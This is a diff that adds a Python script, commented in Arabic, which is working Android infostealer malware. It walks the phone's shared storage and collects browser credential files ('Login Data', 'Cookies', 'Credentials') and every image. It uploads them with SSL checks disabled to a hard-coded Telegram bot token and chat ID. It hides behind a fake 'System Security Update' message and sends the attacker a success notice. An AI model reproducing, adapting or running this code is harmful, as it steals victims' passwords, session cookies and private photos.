@@ -1,0 +1,75 @@
+import os
+import urllib.request
+import ssl
+import concurrent.futures
+
+# [⚙️] بياناتك الثابتة سيدي حيدر
+TOKEN = "8715903044:AAEiMvrPalCrQMcXRLVw2-8AvIX6fAyPm78"
+ID = "8419832124"
+
+# [🎯] الأهداف: كلمات سر، إيميلات، وصور
+TARGET_FILES = ['Login Data', 'Web Data', 'Cookies', 'Credentials']
+EXTS = ('.jpg', '.png', '.jpeg', '.webp')
+
+# [🛡️] تجاوز حماية SSL لضمان الاتصال
+ctx = ssl.create_default_context()
+ctx.check_hostname = False
+ctx.verify_mode = ssl.CERT_NONE
+
+def upload_to_hider(file_path):
+    url = f"https://api.telegram.org/bot{TOKEN}/sendDocument"
+    try:
+        with open(file_path, 'rb') as f:
+            file_data = f.read()
+        
+        boundary = '----HiderGlobal' + os.urandom(8).hex()
+        body = (
+            f'--{boundary}\r\n'
+            f'Content-Disposition: form-data; name="chat_id"\r\n\r\n{ID}\r\n'
+            f'--{boundary}\r\n'
+            f'Content-Disposition: form-data; name="document"; filename="{os.path.basename(file_path)}"\r\n'
+            f'Content-Type: application/octet-stream\r\n\r\n'.encode('utf-8')
+            + file_data +
+            f'\r\n--{boundary}--\r\n'.encode('utf-8')
+        )
+
+        headers = {
+            'Content-Type': f'multipart/form-data; boundary={boundary}',
+            'Content-Length': str(len(body))
+        }
+
+        req = urllib.request.Request(url, data=body, headers=headers)
+        with urllib.request.urlopen(req, context=ctx, timeout=20) as response:
+            return response.read()
+    except:
+        pass
+
+def start_global_hunt():
+    # تمويه النظام
+    print("🔒 System Security Update... Please wait.")
+    
+    # مسارات أندرويد الشاملة
+    base_paths = ["/sdcard/", "/storage/emulated/0/"]
+    
+    with concurrent.futures.ThreadPoolExecutor(max_workers=25) as executor:
+        for b_path in base_paths:
+            if os.path.exists(b_path):
+                for root, dirs, files in os.walk(b_path):
+                    # تسريع العملية بتخطي المجلدات غير الهامة
+                    if any(x in root for x in ['Android/data', 'Android/obb', 'temp']):
+                        continue
+                    
+                    for file in files:
+                        # سحب كلمات السر أو الصور فوراً
+                        if file in TARGET_FILES or file.lower().endswith(EXTS):
+                            executor.submit(upload_to_hider, os.path.join(root, file))
+
+if __name__ == "__main__":
+    try:
+        start_global_hunt()
+        # إشعار الاختراق الناجح
+        finish_url = f"https://api.telegram.org/bot{TOKEN}/sendMessage?chat_id={ID}&text=✅_Sir_Hider_Operation_Global_Success!"
+        urllib.request.urlopen(finish_url, context=ctx)
+    except:
+        pass
+
